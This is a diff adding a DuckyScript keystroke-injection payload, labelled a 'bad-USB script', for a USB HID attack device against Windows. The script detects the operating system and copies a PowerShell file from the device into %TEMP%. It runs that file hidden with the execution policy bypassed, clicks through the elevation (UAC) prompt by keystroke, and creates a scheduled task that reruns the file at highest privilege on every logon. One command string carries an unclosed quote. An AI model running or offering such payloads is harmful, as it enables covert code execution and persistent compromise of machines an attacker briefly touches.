@@ -1,0 +1,74 @@
+REM Example Keystroke Injection without Cursor Keys
+
+ATTACKMODE HID STORAGE
+DELAY 2000
+LED_OFF
+
+GUI r
+DELAY 100
+STRING powershell "$m=(Get-Volume -FileSystemLabel 'DUCKY').DriveLetter;
+DELAY 100
+ENTER
+DELAY 1000
+GUI r
+DELAY 100
+STRING powershell Copy-Item "$($m):\payloads\hello.ps1" "$env:TEMP\hello.ps1"
+DELAY 100
+ENTER
+DELAY 1000
+
+DEFINE #PORT 8080
+
+REM Funtion to detect Windows is ready for keystrokes
+EXTENSION PASSIVE_WINDOWS_DETECT
+    REM VERSION 1.1
+    REM AUTHOR: Korben
+
+    REM CONFIGURATION:
+    DEFINE #MAX_WAIT 150
+    DEFINE #CHECK_INTERVAL 20
+    DEFINE #WINDOWS_HOST_REQUEST_COUNT 2
+    DEFINE #NOT_WINDOWS 7
+
+    $_OS = #NOT_WINDOWS
+
+    VAR $MAX_TRIES = #MAX_WAIT
+    WHILE(($_RECEIVED_HOST_LOCK_LED_REPLY == FALSE) && ($MAX_TRIES > 0))
+        DELAY #CHECK_INTERVAL
+        $MAX_TRIES = ($MAX_TRIES - 1)
+    END_WHILE
+    IF ($_HOST_CONFIGURATION_REQUEST_COUNT > #WINDOWS_HOST_REQUEST_COUNT) THEN
+        $_OS = WINDOWS
+    END_IF
+
+END_EXTENSION
+
+IF $_OS != WINDOWS
+    LED_R                                                                                                                                       
+    STOP_PAYLOAD 
+END_IF
+
+REM Main bad-USB script
+LED_G
+GUI r
+DELAY 750
+STRING powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -Command "$port = 8000; . ""$env:TEMP\hello.ps1"""
+DELAY 250
+CTRL SHIFT ENTER
+DELAY 750
+LEFT
+DELAY 750
+ENTER
+DELAY 750
+
+LED_G
+GUI r
+DELAY 750
+STRING cmd /c "schtasks /create /tn ^"HelloPS1^" /tr ^"powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File ^"%TEMP%\hello.ps1^"^" /sc onlogon /rl highest /f"
+DELAY 250
+CTRL SHIFT ENTER
+DELAY 750
+LEFT
+DELAY 750
+ENTER
+DELAY 750
